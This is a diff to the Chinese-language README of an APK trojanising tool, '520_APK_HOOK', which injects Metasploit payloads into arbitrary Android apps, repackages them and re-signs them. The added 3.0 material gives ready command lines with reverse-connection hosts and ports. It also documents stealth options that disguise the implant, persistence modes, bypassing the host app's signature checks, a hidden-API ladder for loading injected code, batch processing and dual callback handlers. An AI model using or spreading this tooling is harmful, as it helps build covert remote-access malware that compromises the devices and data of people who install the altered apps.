@@ -1,4 +1,4 @@
-# 520_APK_HOOK 2.0
+# 520_APK_HOOK 3.0
 
 > 把 Metasploit payload 注入任意 Android APK，重打包并重新签名。
 > 版本：**2.0.0（Android 17 Ready）**
@@ -94,6 +94,21 @@ python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 --dry-run
 # 马甲包：改包名 + 改显示名 + 4 并发 + 落日志
 python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 \
   --rename-package com.new.pkg --label "新名字" --jobs 4 --log run.log
+
+# 3.0：全套硬活一起上（隐身 + 全保活 + 随机证书 + 签名绕过 + 拆分包）
+python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 \
+  --stealth --keepalive full --cert-profile random --seed mybuild \
+  --sig-bypass --split abi
+
+# 3.0：批量 + 机器可读
+python main.py --batch ./apks -m 6 --lhost 192.0.2.10 --lport 4444
+python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 --json
+
+# 3.0：装上之后自检（装包→启动→抓 logcat→给结论）
+python main.py --doctor -n WorkDir/AllFinish.apk --device <serial>
+
+# 3.0：可选图形界面（没装 PySide6 只提示一句，不影响命令行）
+python main.py --gui
 ```
 
 产物：
@@ -158,12 +173,19 @@ report.json 里写 payload_encrypted_fallback: true
 
 想让低版本机器也走内存加载：用 `--min-sdk 26` 把清单 minSdk 抬上去。
 
-`-m 1` / `-m 3` 会打印「仅 Android 5.0 ~ 9」：
+3.0 起壳不再只有一条隐藏 API 路径，而是逐级降级（任何一级失败都继续下一级，不抛异常）：
 
-```text
-Android 10 起 VMRuntime.setHiddenApiExemptions 对普通 App 全部 denied
-壳拿不到 DexPathList，宿主 dex 注入不进去（Android 13 / 17 真机实测均崩）
-```
+| 级别 | 触发条件 | 做法 |
+|---|---|---|
+| `direct` | API < 29 | `VMRuntime.setHiddenApiExemptions(["L"])` + `DexPathList.makePathElements` |
+| `unsafe` | API 29 ~ 34 | `getDeclaredMethods()` 全量枚举 + 按名/参数个数匹配 + `setAccessible` 兜底 + `invoke` 直调 |
+| `inmemory` | API ≥ 26 | 解密进 `ByteBuffer.allocateDirect` → `InMemoryDexClassLoader` |
+| 落地兜底 | 所有版本 | 解密到 `filesDir/apkhook/host_<pid>/` → `DexClassLoader` + `Class.forName(name, true, hostLoader)` |
+
+`--hiddenapi auto`（默认）走全阶梯，`unsafe`/`inmemory` 只留对应档，`off` 则完全不做豁免——
+但模式 1/3 依赖它加载解密后的宿主 dex，所以 `--hiddenapi off` 配 `-m 1/3` 会**直接拒跑**并提示改用 `-m 6`。
+每一档的结果都写 logcat（tag `steady`）和 `filesDir/apkhook_stage.log`，用 `--log` 能看到
+`隐藏 API 阶梯: direct -> unsafe -> inmemory`。
 
 ### 4.3 全部参数
 
@@ -193,6 +215,21 @@ Android 10 起 VMRuntime.setHiddenApiExemptions 对普通 App 全部 denied
 | `--strict-compat` | 兼容问题直接报错，不自动降级 |
 | `--no-payload-start` | 排障：只装注入探针，不启动 payload |
 | `--mode-help` / `--about` | 打印模式说明 / 版本与归属 |
+| `--hiddenapi {auto,direct,unsafe,inmemory,off}` | 隐藏 API 阶梯（3.0，默认 `auto`）；`off` 与 `-m 1/3` 互斥 |
+| `--keepalive {service,full,none}` | 保活强度（3.0，默认 `service` = 2.x 行为）；`full` 用 `-m 1` 或 `-m 6` 跑 |
+| `--stealth` | 随机入口类/assets 目录/日志名/tag，去 debuggable、通知用宿主 App 名 |
+| `--sig-bypass` | 扫宿主签名校验点 + 注入运行时改写（放在 `super.onCreate()` 之前） |
+| `--no-scan` | 不扫描签名校验点（`--sig-bypass` 仍会扫，因为它需要原指纹） |
+| `--cert-profile {legacy,random,play,self}` | 签名证书（3.0，默认 `legacy`）；`random` 配 `--seed` 可复现 |
+| `--legacy-keystore` | `--cert-profile legacy` 的别名 |
+| `--split {abi,density}` / `--abi` / `--density` | 额外输出拆分包 + `install-multiple` 脚本 |
+| `--lhost2 / --lport2` | 第二段 handler（双回连地址） |
+| `--payload-file FILE` | 用自定义 msf stage dex 代替内置 payload |
+| `--json` | 最后一行输出机器可读 JSON |
+| `--batch DIR` | 目录批量处理，汇总 `batch-report.json` |
+| `--doctor` | 装包 → 启动 → 抓 logcat → 给结论（需要 `-n` 指定成品） |
+| `--device` | `--doctor` 用的设备序列号（多设备时必填） |
+| `--gui` | 可选 PySide6 界面；没装只提示，**纯命令行不受影响** |
 
 ---
 
@@ -206,7 +243,7 @@ python utils/ApkVerifier.py WorkDir/AllFinish.apk
 python utils/ElfAlign.py check --dir some_dir
 python utils/ElfAlign.py align --dir some_dir --page-size 16384
 
-# 端到端自测：5 种 APK 形态 × 5 种模式 + 12 组回归，共 41 组
+# 端到端自测：5 种 APK 形态 × 5 种模式 + 2.0/3.0 回归，共 51 组
 python tests/test_e2e.py            # 全量
 python tests/test_e2e.py base noapp # 只跑指定形态
 
